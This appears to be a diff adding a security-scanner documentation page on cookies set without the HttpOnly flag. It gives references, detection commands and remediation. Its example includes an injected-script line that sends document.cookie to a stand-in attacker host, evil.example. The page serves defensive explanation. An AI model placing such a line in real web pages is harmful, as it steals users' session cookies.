@@ -1,0 +1,50 @@
+---
+title: "Cookie Without HttpOnly"
+description: "A cookie is set without the HttpOnly attribute, so scripts running in the page, including injected ones, can read it."
+vulnerability:
+  finding: "cookie-missing-httponly"
+  severity: "Medium"
+  tools: ["vulnapi","proxyaudit"]
+  owasp: [{"text":"OWASP API8:2023 Security Misconfiguration","href":"https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/"}]
+  cwe: [{"text":"CWE-1004: Sensitive Cookie Without 'HttpOnly' Flag","href":"https://cwe.mitre.org/data/definitions/1004.html"}]
+  checks: {"vulnapi":["misconfiguration.http_cookies_not_http_only"],"proxyaudit":["proxy.headers.cookie_flags"]}
+  cvss: {"score":"5.1","vector":"CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N"}
+  tags: ["cookies"]
+---
+A cookie is set without the HttpOnly attribute, so scripts running in the page, including injected ones, can read it.
+
+## Example
+
+A session cookie without `HttpOnly` is readable by any script on the page, so one XSS flaw leaks it:
+
+```http
+Set-Cookie: session=9f8e7d6c; Path=/; Secure              # script can read it
+// in an injected script
+fetch('https://evil.example/?c=' + document.cookie)
+```
+
+## How to detect it?
+
+### With VulnAPI
+
+To test only this vulnerability, select its checks with `--scans`:
+
+```bash
+vulnapi scan curl [url] --scans misconfiguration.http_cookies_not_http_only
+```
+
+### With ProxyAudit
+
+Scan the reverse proxy or API gateway:
+
+```bash
+proxyaudit scan [url]
+```
+
+## What is the impact?
+
+A cross-site scripting flaw becomes session theft: injected JavaScript reads the cookie through `document.cookie` and sends it to the attacker.
+
+## How to remediate?
+
+Set `HttpOnly` on every cookie scripts do not need, session cookies first: `Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Lax`.
